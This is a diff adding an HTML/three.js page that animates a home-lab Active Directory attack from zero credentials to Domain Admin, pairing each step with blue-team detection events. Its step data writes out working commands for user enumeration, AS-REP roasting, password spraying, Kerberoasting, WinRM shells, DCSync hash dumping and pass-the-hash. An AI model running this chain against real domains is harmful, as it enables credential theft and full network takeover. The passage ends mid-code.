@@ -1,0 +1,880 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>lab.local attack replay</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%2305060a%22/%3E%3Cpath%20d%3D%22M4%2018L10%2012L15%2015L20%206%22%20fill%3D%22none%22%20stroke%3D%22%23ff3d2e%22%20stroke-width%3D%222%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Ccircle%20cx%3D%224%22%20cy%3D%2218%22%20r%3D%222.3%22%20fill%3D%22%23fff%22/%3E%3Ccircle%20cx%3D%2210%22%20cy%3D%2212%22%20r%3D%221.8%22%20fill%3D%22%23fff%22/%3E%3Ccircle%20cx%3D%2215%22%20cy%3D%2215%22%20r%3D%221.8%22%20fill%3D%22%23fff%22/%3E%3Crect%20x%3D%2217.4%22%20y%3D%223.4%22%20width%3D%225.2%22%20height%3D%225.2%22%20rx%3D%221.2%22%20fill%3D%22%23ff3d2e%22/%3E%3C/svg%3E">
+<meta name="description" content="From zero credentials to Domain Admin in seven moves, replayed in 3D. Every command is documented in the repository.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Familjen+Grotesk:wght@400;500;600;700&family=Martian+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:dark;--bg:#05060a;--ink:#eef0f6;--mid:#99a0b3;--line:rgba(255,255,255,.13);--red:#ff3d2e;--gold:#ffcf3d;--cyan:#6fd3ff;--sans:"Familjen Grotesk","Helvetica Neue",Arial,sans-serif;--mono:"Martian Mono",ui-monospace,Consolas,monospace}
+*{box-sizing:border-box;min-width:0}
+html,body{height:100%}
+body{margin:0;background:var(--bg);color:var(--ink);font:400 17px/1.55 var(--sans);overflow:hidden}
+a{color:inherit}
+a:focus-visible,button:focus-visible{outline:2px solid var(--cyan);outline-offset:3px}
+button{font:inherit;color:inherit}
+.app{position:relative;height:100%;min-height:620px;overflow:hidden;user-select:none}
+#stage{position:absolute;inset:0;width:100%;height:100%;display:block}
+#labels{position:absolute;inset:0;pointer-events:none}
+.lab{position:absolute;left:0;top:0;font:500 10.5px var(--mono);color:#cfd4e3;background:rgba(5,6,10,.7);border:1px solid var(--line);padding:3px 7px;border-radius:3px;white-space:nowrap}
+.lab.pw{color:#fff;background:rgba(255,61,46,.92);border-color:var(--red)}
+.lab.dc{color:#1a1400;background:var(--gold);border-color:var(--gold)}
+.lab.da{color:#1a1400;background:var(--gold);border-color:#fff;box-shadow:0 0 18px rgba(255,207,61,.7)}
+.vig{position:absolute;inset:0;pointer-events:none;background:radial-gradient(120% 90% at 55% 40%,transparent 50%,rgba(5,6,10,.85) 100%)}
+.msg{position:absolute;inset:0;display:grid;place-items:center;color:var(--mid);font:13px var(--mono);text-align:center;padding:24px;pointer-events:none}
+
+.top{position:absolute;inset:0 0 auto;display:flex;justify-content:space-between;align-items:center;gap:14px;padding:18px max(3vw,16px)}
+.top .m{font:500 11.5px var(--mono);color:var(--mid)}
+.top .m b{color:var(--ink);font-weight:500}
+.top .m{display:inline-flex;align-items:center;flex-wrap:wrap;gap:0 4px}
+.logo{width:26px;height:26px;flex:none;margin-right:9px}
+.top a{font:500 14px var(--sans);text-decoration:none;border:1px solid var(--line);border-radius:999px;padding:0 16px;min-height:42px;display:inline-flex;align-items:center;gap:6px;background:rgba(5,6,10,.5);transition:background .2s}
+.top a:hover{background:rgba(255,255,255,.1)}
+
+/* caption */
+.cap{position:absolute;left:max(3vw,16px);top:76px;bottom:104px;width:min(520px,calc(100% - 32px));display:flex;flex-direction:column;justify-content:flex-end;transition:opacity .4s,transform .4s;pointer-events:none}
+.cap > *{pointer-events:auto}
+.cap.hide{opacity:0;transform:translateY(10px)}
+.card{background:rgba(9,11,17,.72);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);border:1px solid var(--line);border-radius:14px;padding:22px 24px;overflow:auto;max-height:100%}
+.k{display:flex;gap:10px;align-items:center;flex-wrap:wrap;margin-bottom:10px;font:500 11px var(--mono);color:var(--mid)}
+.k .n{color:var(--red)}
+.k .t{border:1px solid rgba(111,211,255,.45);color:var(--cyan);border-radius:4px;padding:2px 6px}
+.cap h2{font:700 clamp(26px,2.8vw,36px)/1.05 var(--sans);letter-spacing:-.02em;margin:0 0 10px}
+.cap p{margin:0 0 14px;color:#c9cede;font-size:16px}
+.term{font:12px/1.7 var(--mono);background:rgba(0,0,0,.55);border:1px solid var(--line);border-radius:8px;padding:12px 14px;margin:0 0 14px;color:#dfe3ee;overflow-x:auto;white-space:pre;min-height:90px}
+.term .c{color:var(--red)}.term .o{color:#8f97ad}.term .g{color:#7ef0b0}
+.term .cur{display:inline-block;width:7px;height:13px;background:var(--ink);vertical-align:-2px;animation:blink 1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+.blue{border-top:1px solid var(--line);padding-top:12px;display:grid;grid-template-columns:auto minmax(0,1fr);gap:10px;align-items:start}
+.blue span{font:500 10.5px var(--mono);color:var(--cyan);border:1px solid rgba(111,211,255,.45);border-radius:4px;padding:2px 6px;margin-top:2px;white-space:nowrap}
+.blue p{margin:0;font-size:14.5px;color:#d7dbe6}
+
+.hero{position:absolute;left:50%;top:50%;transform:translate(-50%,-55%);width:min(900px,calc(100% - 32px));text-align:center;transition:opacity .5s}
+.hero.hide{opacity:0;pointer-events:none}
+.hero .k{justify-content:center}
+.hero h1{font:700 clamp(42px,7vw,96px)/1 var(--sans);letter-spacing:-.035em;margin:0 0 14px}
+.hero h1 em{font-style:normal;color:var(--red)}
+.hero p{font-size:clamp(17px,1.7vw,21px);color:var(--mid);margin:0 auto;max-width:48ch}
+.recap{display:grid;gap:14px}
+.chain{display:flex;flex-wrap:wrap;gap:6px;align-items:center;font:500 11px var(--mono)}
+.chain span{border:1px solid var(--line);border-radius:4px;padding:3px 7px;background:rgba(255,255,255,.04)}
+.chain i{color:var(--red);font-style:normal}
+.broke{margin:0;padding-left:18px;color:#d7dbe6;font-size:15px}
+.broke li{margin:3px 0}
+.btns{display:flex;gap:10px;flex-wrap:wrap}
+.btn{display:inline-flex;align-items:center;gap:8px;min-height:46px;padding:0 20px;border-radius:999px;font-weight:600;text-decoration:none;border:1px solid var(--line);background:rgba(255,255,255,.05);cursor:pointer;transition:transform .2s,background .2s}
+.btn:hover{transform:translateY(-2px);background:rgba(255,255,255,.12)}
+.btn.p{background:#fff;color:#0b0c10;border-color:#fff}
+.pop{position:absolute;right:28px;top:50%;z-index:6;width:min(340px,calc(100% - 56px));padding:20px 22px;border-radius:14px;background:rgba(9,11,17,.78);backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);border:1px solid var(--line);box-shadow:0 24px 60px rgba(0,0,0,.45);opacity:0;transform:translate(14px,-50%);pointer-events:none;transition:opacity .22s ease,transform .32s cubic-bezier(.2,.7,.2,1)}
+.pop.on{opacity:1;transform:translate(0,-50%)}
+.pop .k{font:500 11px var(--mono);color:#9aa3ba;letter-spacing:.02em}
+.pop .k b{color:var(--red);font-weight:500}
+.pop h3{margin:8px 0 12px;font-size:24px;line-height:1.1;letter-spacing:-.01em}
+.pop .used{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px}
+.pop .used span{font:500 11px var(--mono);border:1px solid var(--line);border-radius:4px;padding:3px 7px;background:rgba(255,255,255,.04)}
+.pop .used em{font-style:normal;color:#7f8aa6;margin-left:6px}
+.pop p{margin:0;color:#d7dbe6;font-size:15px;line-height:1.55}
+.pop .det{margin-top:12px;padding-top:12px;border-top:1px solid var(--line);font-size:13.5px;color:#aab2c6}
+.pop .det i{font:500 11px var(--mono);font-style:normal;color:#6fd3ff;border:1px solid rgba(111,211,255,.35);border-radius:4px;padding:1px 6px;margin-right:8px}
+.lab.hov{background:#fff;color:#05060a;border-color:#fff}
+.hint{display:block;font:500 11px var(--mono);color:#7f8aa6;margin-top:2px}
+@media(max-width:760px){.pop{top:76px;right:14px;width:calc(100% - 28px);transform:translateY(-8px)}.pop.on{transform:none}.pop h3{font-size:20px}.pop p{font-size:14px}}
+@media(max-width:760px){.cap{top:auto;bottom:100px;max-height:56%}.term{display:none}.cap p{font-size:15px}}
+
+.ctrl{position:absolute;left:max(3vw,16px);right:max(3vw,16px);bottom:24px;display:flex;align-items:center;gap:12px}
+.ib{flex:none;width:44px;height:44px;border-radius:50%;border:1px solid var(--line);background:rgba(9,11,17,.6);cursor:pointer;display:grid;place-items:center;transition:background .2s}
+.ib:hover{background:rgba(255,255,255,.12)}
+.ib svg{width:15px;height:15px;fill:currentColor}
+.segs{flex:1;display:grid;grid-template-columns:repeat(9,minmax(0,1fr));gap:5px}
+.seg{background:none;border:0;padding:8px 0 0;cursor:pointer;text-align:left;font:500 10.5px var(--mono);color:var(--mid);min-height:44px;overflow:hidden;white-space:nowrap;text-overflow:ellipsis}
+.seg i{display:block;height:3px;border-radius:2px;background:var(--line);position:relative;overflow:hidden;margin-bottom:8px}
+.seg i b{position:absolute;inset:0;width:0;background:var(--red)}
+.seg.on{color:var(--ink)}
+@media(max-width:900px){.seg span{display:none}}
+
+@media(prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<div class="app" id="app">
+  <canvas id="stage" aria-hidden="true"></canvas>
+  <div id="labels" aria-hidden="true"></div>
+  <aside id="hostpop" class="pop" aria-live="polite"></aside>
+  <div class="vig"></div>
+  <div class="msg" id="msg">booting lab.local</div>
+
+  <div class="top">
+    <span class="m"><svg class="logo" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 18L10 12L15 15L20 6" fill="none" stroke="#ff3d2e" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/><circle cx="4" cy="18" r="2.3" fill="#fff"/><circle cx="10" cy="12" r="1.8" fill="#fff"/><circle cx="15" cy="15" r="1.8" fill="#fff"/><rect x="17.4" y="3.4" width="5.2" height="5.2" rx="1.2" fill="#ff3d2e"/></svg><b>lab.local</b> · 192.168.56.0/24 · isolated home lab</span>
+    <a href="https://github.com/NikitaVolovik/active-directory-attack-lab">Write up on GitHub ↗</a>
+  </div>
+
+  <div class="hero" id="hero">
+    <div class="k"><span class="n">attack replay</span> · 1 domain controller · 0 starting credentials</div>
+    <h1>Zero credentials to <em>Domain Admin.</em></h1>
+    <p>A full Active Directory attack on a small home lab, replayed in seven moves. Every command is real and documented in the repository.</p>
+  </div>
+  <div class="cap hide" id="cap" aria-live="polite"></div>
+
+  <div class="ctrl">
+    <button class="ib" id="play" aria-label="Pause"><svg viewBox="0 0 16 16" id="playIcon"><rect x="3" y="2" width="3.5" height="12"/><rect x="9.5" y="2" width="3.5" height="12"/></svg></button>
+    <div class="segs" id="segs"></div>
+    <button class="ib" id="next" aria-label="Next step"><svg viewBox="0 0 16 16"><path d="M5 2l7 6-7 6z"/></svg></button>
+  </div>
+</div>
+
+<script src="three.min.js"></script>
+<script>
+(() => {
+  const calm = matchMedia("(prefers-reduced-motion: reduce)").matches;
+  const $ = id => document.getElementById(id);
+  const esc = s => s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+
+  /* steps: command lines start with $, output lines are plain, ok lines start with + */
+  const STEPS = [
+    {seg:"Intro"},
+    {seg:"Recon", n:"Step 1 of 7", tac:"Discovery", tech:"T1046 · T1087.002", h:"Port 88 gives the DC away.",
+     p:"A scan of the domain controller shows Kerberos on 88, LDAP on 389 and SMB on 445. Only a DC hands out Kerberos tickets. kerbrute then asks Kerberos which guessed usernames are real, with no password at all.",
+     term:["$ nmap -Pn -sV -p 53,88,389,445,3389 192.168.56.10","88/tcp   open  kerberos-sec","389/tcp  open  ldap  (Domain: lab.local)","$ kerbrute userenum -d lab.local --dc 192.168.56.10 users.txt","+ VALID USERNAME: mturner@lab.local","+ VALID USERNAME: jsmith@lab.local"],
+     blue:"One host touching many AD ports, then a burst of Kerberos AS requests. Names that don't exist come back as event 4768 failures with code 0x6."},
+    {seg:"AS-REP", n:"Step 2 of 7", tac:"Credential access", tech:"T1558.004", h:"No password needed.",
+     p:"mturner has Kerberos pre-authentication turned off. Anyone can ask the DC for that account's AS-REP, which contains a hash that cracks offline.",
+     term:["$ GetNPUsers.py lab.local/ -usersfile users.txt -no-pass -format hashcat","+ $krb5asrep$23$mturner@LAB.LOCAL:3f9a...","$ hashcat -m 18200 asrep.hash rockyou.txt","+ Status: Cracked"],
+     blue:"Event 4768 with Pre-Authentication Type 0. Accounts with pre-auth disabled should be a short, reviewed list."},
+    {seg:"Spray", n:"Step 3 of 7", tac:"Credential access", tech:"T1110.003", h:"One password, every user.",
+     p:"One guess per account avoids lockouts and still catches reused passwords. A single seasonal password opens two more accounts: jsmith and bwilson.",
+     term:["$ kerbrute passwordspray -d lab.local --dc 192.168.56.10 users.txt 'Autumn2025!'","+ VALID LOGIN: jsmith@lab.local","+ VALID LOGIN: bwilson@lab.local"],
+     blue:"Many 4771 pre-authentication failures, one per account, from a single source within seconds."},
+    {seg:"Kerberoast", n:"Step 4 of 7", tac:"Credential access", tech:"T1558.003", h:"Any user can ask for a ticket.",
+     p:"Logged in as jsmith, any authenticated user can request service tickets for accounts with an SPN. The tickets are encrypted with the service account's password, so they crack offline.",
+     term:["$ GetUserSPNs.py lab.local/jsmith -dc-ip 192.168.56.10 -request","+ $krb5tgs$23$*svc_web$LAB.LOCAL$...","$ hashcat -m 13100 kerb.hash rockyou.txt","+ svc_web cracked"],
+     blue:"Event 4769 service ticket requests with encryption type 0x17 (RC4), several SPNs from one user in a short time."},
+    {seg:"Shell", n:"Step 5 of 7", tac:"Lateral movement", tech:"T1021.006", h:"A shell on the DC.",
+     p:"svc_web is a member of Remote Management Users, so its cracked password turns into a PowerShell session on the domain controller over WinRM.",
+     term:["$ evil-winrm -i 192.168.56.10 -u svc_web -p '********'","Evil-WinRM shell v3","+ *Evil-WinRM* PS C:\\Users\\svc_web\\Documents>"],
+     blue:"A 4624 network logon for a service account on the DC, followed by wsmprovhost.exe spawning PowerShell."},
+    {seg:"DCSync", n:"Step 6 of 7", tac:"Credential access", tech:"T1003.006", h:"Every hash in the domain.",
+     p:"mturner's group was granted directory replication rights. That lets a normal user pretend to be a domain controller and copy every password hash, including Administrator and krbtgt.",
+     term:["$ secretsdump.py lab.local/mturner@192.168.56.10 -just-dc","[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)","+ Administrator:500:aad3b435...:********:::","+ krbtgt:502:aad3b435...:********:::"],
+     blue:"Event 4662 on the DC with the DS-Replication-Get-Changes-All right, requested by an account that is not a domain controller."},
+    {seg:"PtH", n:"Step 7 of 7", tac:"Lateral movement", tech:"T1550.002", h:"Log in with the hash alone.",
+     p:"The Administrator NT hash is enough to authenticate. No cracking needed: pass-the-hash gives a session as Domain Admin.",
+     term:["$ evil-winrm -i 192.168.56.10 -u Administrator -H <ADMIN_NT_HASH>","+ *Evil-WinRM* PS C:\\Users\\Administrator\\Documents> whoami","+ lab\\administrator"],
+     blue:"A 4624 type 3 NTLM logon as Administrator from a workstation that never logs in as Administrator."},
+    {seg:"Recap", recap:true}
+  ];
+  const HOLD = [4.5, 9, 8.5, 7.5, 9, 7.5, 9, 8, 99];
+  const LAST = STEPS.length - 1;
+
+  const recapHTML = `<div class="card recap">
+    <div class="k"><span class="n">recap</span> · domain owned in 7 moves</div>
+    <h2>What broke this domain</h2>
+    <div class="chain"><span>recon</span><i>→</i><span>AS-REP roast</span><i>→</i><span>spray</span><i>→</i><span>Kerberoast</span><i>→</i><span>WinRM</span><i>→</i><span>DCSync</span><i>→</i><span>pass-the-hash</span></div>
+    <ul class="broke">
+      <li>Kerberos pre-authentication disabled on a user account</li>
+      <li>A seasonal password reused across accounts</li>
+      <li>A weak password on a service account with an SPN</li>
+      <li>That service account allowed to log in to the DC remotely</li>
+      <li>Replication rights granted to a non admin group</li>
+    </ul>
+    <span class="hint" data-hint>Point at any machine to see its part in the attack.</span>
+    <div class="btns"><a class="btn p" href="https://github.com/NikitaVolovik/active-directory-attack-lab">Read the write up ↗</a><button class="btn" data-act="replay">Watch again</button></div>
+  </div>`;
+
+  /* captions */
+  const cap = $("cap"), hero = $("hero");
+  let shown = -1, typeRun = 0;
+  const typeTerm = async (el, lines, id) => {
+    const wait = ms => new Promise(r => setTimeout(r, ms));
+    for (const ln of lines) {
+      if (id !== typeRun) return;
+      const row = document.createElement("div");
+      const isCmd = ln.startsWith("$ "), isOk = ln.startsWith("+ ");
+      const text = isCmd || isOk ? ln.slice(2) : ln;
+      row.className = isCmd ? "" : isOk ? "g" : "o";
+      el.append(row);
+      if (isCmd && !calm) {
+        const pre = document.createElement("span"); pre.className = "c"; pre.textContent = "$ "; row.append(pre);
+        const cur = document.createElement("span"); cur.className = "cur"; row.append(cur);
+        for (const ch of text) { if (id !== typeRun) return; cur.before(ch); await wait(14); }
+        cur.remove(); await wait(260);
+      } else { row.innerHTML = (isCmd ? '<span class="c">$ </span>' : "") + esc(text); await wait(calm ? 0 : 160); }
+    }
+  };
+  const showCap = i => {
+    if (i === shown) return; shown = i; const id = ++typeRun;
+    hero.classList.toggle("hide", i !== 0);
+    cap.classList.add("hide");
+    setTimeout(() => {
+      if (id !== typeRun) return;
+      if (i === 0) { cap.innerHTML = ""; return; }
+      const s = STEPS[i];
+      cap.innerHTML = s.recap ? recapHTML : `<div class="card">
+        <div class="k"><span class="n">${s.n}</span><span>${s.tac}</span><span class="t">ATT&amp;CK ${s.tech}</span></div>
+        <h2>${s.h}</h2><p>${s.p}</p><div class="term"></div>
+        <div class="blue"><span>blue team</span><p>${s.blue}</p></div></div>`;
+      cap.classList.remove("hide");
+      if (s.term) typeTerm(cap.querySelector(".term"), s.term, id);
+    }, 320);
+  };
+
+  /* timeline */
+  let cur = 0, p = 0, playing = !calm, holdLeft = HOLD[0];
+  const segsEl = $("segs"), playBtn = $("play"), playIcon = $("playIcon");
+  segsEl.innerHTML = STEPS.map((s, i) => `<button class="seg" data-i="${i}" aria-label="Go to ${s.seg}"><i><b></b></i><span>${s.seg}</span></button>`).join("");
+  const segs = [...segsEl.children];
+  const setPlay = on => { playing = on; playBtn.setAttribute("aria-label", on ? "Pause" : "Play"); playIcon.innerHTML = on ? '<rect x="3" y="2" width="3.5" height="12"/><rect x="9.5" y="2" width="3.5" height="12"/>' : '<path d="M4 2l10 6-10 6z"/>'; };
+  setPlay(playing);
+  const go = i => { cur = Math.max(0, Math.min(LAST, i)); holdLeft = HOLD[cur]; };
+  const replay = () => { p = 0; go(0); shown = -1; setPlay(true); };
+  segs.forEach(b => b.addEventListener("click", () => go(+b.dataset.i)));
+  playBtn.addEventListener("click", () => { if (cur === LAST && !playing) replay(); else setPlay(!playing); });
+  $("next").addEventListener("click", () => go(cur + 1));
+  cap.addEventListener("click", e => { if (e.target.closest("[data-act=replay]")) replay(); });
+  addEventListener("keydown", e => {
+    if (e.key === "ArrowRight" || e.key === "ArrowDown") go(cur + 1);
+    else if (e.key === "ArrowLeft" || e.key === "ArrowUp") go(cur - 1);
+    else if (e.key === " ") { e.preventDefault(); setPlay(!playing); }
+  });
+  let wheelLock = 0;
+  $("app").addEventListener("wheel", e => { if (e.target.closest(".card")) return; const t = performance.now(); if (t < wheelLock || Math.abs(e.deltaY) < 20) return; wheelLock = t + 900; go(cur + (e.deltaY > 0 ? 1 : -1)); }, {passive: true});
+  let t0t = null;
+  $("app").addEventListener("touchstart", e => { t0t = e.touches[0]; }, {passive: true});
+  $("app").addEventListener("touchend", e => { if (!t0t) return; const t = e.changedTouches[0], dx = t.clientX - t0t.clientX, dy = t.clientY - t0t.clientY; if (Math.abs(dx) > 60 && Math.abs(dx) > Math.abs(dy)) go(cur + (dx < 0 ? 1 : -1)); t0t = null; }, {passive: true});
+
+  const tick = dt => {
+    const gap = cur - p, speed = Math.abs(gap) > 1.2 ? 1.4 : 1 / 2.2;
+    if (Math.abs(gap) > .0005) p += Math.sign(gap) * Math.min(Math.abs(gap), dt * speed);
+    else { p = cur; if (playing && cur < LAST) { holdLeft -= dt; if (holdLeft <= 0) go(cur + 1); } }
+    if (cur === LAST && Math.abs(p - LAST) < .01 && playing) setPlay(false);
+    if (Math.abs(p - cur) < .3) showCap(cur);
+    segs.forEach((s, i) => { s.classList.toggle("on", i === cur); s.firstChild.firstChild.style.width = (Math.max(0, Math.min(1, p - i + 1)) * 100) + "%"; });
+  };
+
+  const msg = $("msg");
+  let scene3d = null;
+  if (window.THREE) { try { scene3d = build3d(); } catch (e) { msg.textContent = "The 3D scene could not start: " + e.message; } }
+  else msg.textContent = "The 3D library did not load in this browser.";
+  if (scene3d) msg.remove();
+  let last = performance.now();
+  const loop = now => {
+    const dt = Math.min(.05, (now - last) / 1000); last = now;
+    tick(calm ? 1 : dt);
+    if (scene3d) { try { scene3d(now, dt); } catch (e) { msg.textContent = "The 3D scene stopped: " + e.message; $("app").append(msg); scene3d = null; } }
+    requestAnimationFrame(loop);
+  };
+  requestAnimationFrame(loop);
+
+  function build3d() {
+    const cv = $("stage"), app = $("app");
+    const renderer = new THREE.WebGLRenderer({canvas: cv, antialias: true, powerPreference: "high-performance"});
+    let DPR = Math.min(devicePixelRatio || 1, 1.5);
+    renderer.setPixelRatio(DPR);
+    renderer.shadowMap.enabled = true;
+    renderer.shadowMap.type = THREE.PCFSoftShadowMap;
+    renderer.toneMapping = THREE.ACESFilmicToneMapping;
+    renderer.toneMappingExposure = .95;
+    const L = h => new THREE.Color(h).convertSRGBToLinear();
+    const scene = new THREE.Scene();
+    const FOG = new THREE.Color(.0035, .0045, .008);
+    scene.background = FOG.clone();
+    scene.fog = new THREE.FogExp2(FOG.clone(), .034);
+    const camera = new THREE.PerspectiveCamera(40, 1, .25, 90);
+    const ANI = renderer.capabilities && renderer.capabilities.getMaxAnisotropy ? Math.min(8, renderer.capabilities.getMaxAnisotropy()) : 4;
+
+    /* procedural textures */
+    const cvs = (w, h, draw) => { const c = document.createElement("canvas"); c.width = w; c.height = h; draw(c.getContext("2d"), w, h); return c; };
+    const ctex = (c, rx = 1, ry = 1, srgb = true) => { const t = new THREE.CanvasTexture(c); t.wrapS = t.wrapT = THREE.RepeatWrapping; t.repeat.set(rx, ry); t.anisotropy = ANI; if (srgb) t.encoding = THREE.sRGBEncoding; return t; };
+    const speckle = (g, w, h, n, a, s = 2) => { for (let i = 0; i < n; i++) { const v = Math.random() < .5 ? 0 : 255; g.fillStyle = `rgba(${v},${v},${v},${Math.random() * a})`; g.fillRect(Math.random() * w, Math.random() * h, s, s); } };
+    const blotch = (g, w, h, n, a) => { for (let i = 0; i < n; i++) { const x = Math.random() * w, y = Math.random() * h, r = 20 + Math.random() * 90, v = Math.random() < .5 ? 0 : 255, gr = g.createRadialGradient(x, y, 0, x, y, r); gr.addColorStop(0, `rgba(${v},${v},${v},${a})`); gr.addColorStop(1, `rgba(${v},${v},${v},0)`); g.fillStyle = gr; g.fillRect(x - r, y - r, r * 2, r * 2); } };
+    const radial = (inner, outer) => cvs(128, 128, (g, w) => { const gr = g.createRadialGradient(w / 2, w / 2, 0, w / 2, w / 2, w / 2); gr.addColorStop(0, inner); gr.addColorStop(.25, inner.replace(/[\d.]+\)$/, ".45)")); gr.addColorStop(1, outer); g.fillStyle = gr; g.fillRect(0, 0, w, w); });
+
+    const tileTex = ctex(cvs(512, 512, (g, w, h) => {
+      g.fillStyle = "#1d2026"; g.fillRect(0, 0, w, h); blotch(g, w, h, 18, .02); speckle(g, w, h, 14000, .05);
+      g.strokeStyle = "rgba(0,0,0,.9)"; g.lineWidth = 5; g.strokeRect(0, 0, w, h);
+      g.strokeStyle = "rgba(255,255,255,.07)"; g.lineWidth = 2; g.strokeRect(5, 5, w - 10, h - 10);
+    }), 100, 100);
+    const roughTex = ctex(cvs(512, 512, (g, w, h) => { g.fillStyle = "#6a6a6a"; g.fillRect(0, 0, w, h); blotch(g, w, h, 30, .04); speckle(g, w, h, 6000, .12); }), 5, 5, false);
+    const perfTex = ctex(cvs(256, 256, (g, w, h) => {
+      g.fillStyle = "#24272e"; g.fillRect(0, 0, w, h);
+      g.fillStyle = "#07080a"; for (let y = 16; y < h; y += 22) for (let x = 16; x < w; x += 22) { g.beginPath(); g.arc(x, y, 6.5, 0, 7); g.fill(); }
+      g.strokeStyle = "rgba(0,0,0,.9)"; g.lineWidth = 5; g.strokeRect(0, 0, w, h);
+    }));
+    const holes = ctex(cvs(64, 64, (g, w) => { g.fillStyle = "#fff"; g.fillRect(0, 0, w, w); g.fillStyle = "#000"; for (const [x, y] of [[16, 16], [48, 16], [32, 48], [0, 48], [64, 48]]) { g.beginPath(); g.arc(x, y, 12, 0, 7); g.fill(); } }), 1, 1, false);
+    const woodTex = ctex(cvs(512, 128, (g, w, h) => {
+      g.fillStyle = "#1c1916"; g.fillRect(0, 0, w, h);
+      for (let i = 0; i < 70; i++) { const y = Math.random() * h; g.strokeStyle = `rgba(${Math.random() < .5 ? "0,0,0" : "255,235,210"},${.03 + Math.random() * .06})`; g.lineWidth = .5 + Math.random() * 2; g.beginPath(); g.moveTo(0, y); for (let x = 0; x <= w; x += 32) g.lineTo(x, y + Math.sin(x / 60 + i) * 3); g.stroke(); }
+      speckle(g, w, h, 2000, .05, 1);
+    }));
+    const wallTex = ctex(cvs(512, 512, (g, w, h) => { g.fillStyle = "#0c0e12"; g.fillRect(0, 0, w, h); blotch(g, w, h, 30, .04); speckle(g, w, h, 6000, .05); g.fillStyle = "rgba(0,0,0,.85)"; g.fillRect(0, 0, w, 6); g.fillRect(0, 0, 6, h); g.fillStyle = "rgba(255,255,255,.05)"; g.fillRect(6, 6, w, 2); }), 24, 6);
+    const fabricTex = ctex(cvs(128, 128, (g, w, h) => { g.fillStyle = "#23262d"; g.fillRect(0, 0, w, h); for (let y = 0; y < h; y += 2) { g.fillStyle = `rgba(0,0,0,${.08 + Math.random() * .08})`; g.fillRect(0, y, w, 1); } speckle(g, w, h, 1500, .1, 1); }), 3, 3);
+    const keysTex = ctex(cvs(512, 160, (g, w, h) => {
+      g.fillStyle = "#0c0d10"; g.fillRect(0, 0, w, h);
+      const rows = [15, 14, 13, 12, 9]; rows.forEach((n, r) => { const kw = (w - 16) / 15; let x = 8 + (15 - n) * kw / 2; for (let i = 0; i < n; i++) { const ww = r === 4 && i === 4 ? kw * 6 : kw; g.fillStyle = "#1d2027"; g.fillRect(x + 2, 8 + r * 30 + 2, ww - 4, 26); g.fillStyle = "rgba(255,255,255,.08)"; g.fillRect(x + 2, 8 + r * 30 + 2, ww - 4, 2); x += ww; } });
+    }));
+    const glowTex = new THREE.CanvasTexture(radial("rgba(255,255,255,1)", "rgba(255,255,255,0)"));
+    const shaftTex = new THREE.CanvasTexture(cvs(8, 256, (g, w, h) => { const gr = g.createLinearGradient(0, 0, 0, h); gr.addColorStop(0, "rgba(255,255,255,.9)"); gr.addColorStop(.6, "rgba(255,255,255,.18)"); gr.addColorStop(1, "rgba(255,255,255,0)"); g.fillStyle = gr; g.fillRect(0, 0, w, h); }));
+
+    /* reflections: a dark room with soft strip lights */
+    try {
+      const env = new THREE.Scene(); env.background = new THREE.Color(.002, .003, .006);
+      const strip = (w, h, x, y, z, c, k) => { const m = new THREE.Mesh(new THREE.PlaneGeometry(w, h), new THREE.MeshBasicMaterial({color: L(c).multiplyScalar(k), side: THREE.DoubleSide, toneMapped: false})); m.position.set(x, y, z); m.lookAt(0, 0, 0); env.add(m); };
+      strip(16, .8, 0, 9, -4, 0xdfe8ff, 3); strip(16, .8, 0, 9, 2, 0xdfe8ff, 3); strip(16, .8, 0, 9, 8, 0xdfe8ff, 3);
+      strip(1, 9, -12, 4, 0, 0x5b7cff, .5); strip(1, 9, 12, 4, -4, 0x6fd3ff, .4); strip(30, 30, 0, -10, 0, 0x020306, 1);
+      const pm = new THREE.PMREMGenerator(renderer);
+      scene.environment = pm.fromScene(env, .03).texture; pm.dispose();
+    } catch (e) {}
+
+    /* lights */
+    scene.add(new THREE.HemisphereLight(L(0x8a96b8), L(0x040506), .16));
+    const key = new THREE.DirectionalLight(L(0xe8eeff), .9); key.position.set(9, 20, 10);
+    key.castShadow = true; key.shadow.mapSize.set(2048, 2048); key.shadow.bias = -.0003; key.shadow.normalBias = .025; key.shadow.radius = 4;
+    Object.assign(key.shadow.camera, {left: -17, right: 17, top: 17, bottom: -17, near: 2, far: 50});
+    scene.add(key);
+    const rim = new THREE.DirectionalLight(L(0x3d5cff), .28); rim.position.set(-14, 9, -16); scene.add(rim);
+    const spots = [];
+    [[-4.5, 5.5], [4.5, 5], [1, -3.5], [-11, 7]].forEach(([x, z], i) => {
+      const s = new THREE.SpotLight(L(i === 3 ? 0xff7a6a : 0xdfe6ff), i === 3 ? 5 : 11, 16, .5, .8, 1.5);
+      s.position.set(x, 10, z); s.target.position.set(x, 0, z); scene.add(s, s.target); spots.push(s);
+    });
+    const redLight = new THREE.PointLight(L(0xff3d2e), 0, 38, 1.4); redLight.position.set(0, 7, 0); scene.add(redLight);
+    const pktLights = [0, 1].map(() => { const l = new THREE.PointLight(0xffffff, 0, 6, 2); scene.add(l); return l; });
+
+    /* floor: polished raised floor tiles with a real mirror under a thin glaze */
+    let mirror = null, frame = 0;
+    if (THREE.Reflector) {
+      try {
